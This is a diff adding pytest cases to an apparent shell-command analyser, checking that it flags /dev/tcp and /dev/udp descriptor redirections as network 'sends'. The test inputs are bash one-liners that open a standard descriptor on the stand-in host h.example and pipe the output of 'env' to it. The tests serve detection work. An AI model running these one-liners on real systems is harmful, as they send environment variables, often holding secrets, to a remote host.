@@ -167,3 +167,23 @@ def test_N6_a_copy_of_a_network_descriptor_is_a_send_inside_a_group():
 ])
 def test_N6_a_descriptor_that_is_no_copy_of_a_network_one_stays_a_write(text):
     assert sh(text) == [(len(text.splitlines()), "E1", "write")], text
+
+
+@pytest.mark.parametrize("text", [
+    "exec 0<>/dev/tcp/h.example/80\nenv >&0\n",         # the item's own snippet
+    "exec 0</dev/udp/h.example/53\nenv >&0\n",
+    "exec 2>/dev/tcp/h.example/80\nenv >&2\n",
+    "exec 1<>/dev/tcp/h.example/80\nenv\n",            # plain stdout once fd 1 is the connection
+    "exec 3<>/dev/tcp/h.example/80\nexec 1>&3\nenv\n",
+    "exec 3<>/dev/tcp/h.example/80\nexec 0<&3\nenv >&0\n",
+])
+def test_N6_a_standard_descriptor_opened_on_the_network_is_a_send(text):
+    assert sh(text) == [(len(text.splitlines()), "E1", "send")], text
+
+
+@pytest.mark.parametrize("text", [
+    "exec 2>f\nenv >&2\n",
+    "exec 1>f\nenv\n",
+])
+def test_N6_a_standard_descriptor_that_is_a_file_is_no_send(text):
+    assert [r for r in sh(text) if r[2] == "send"] == [], text
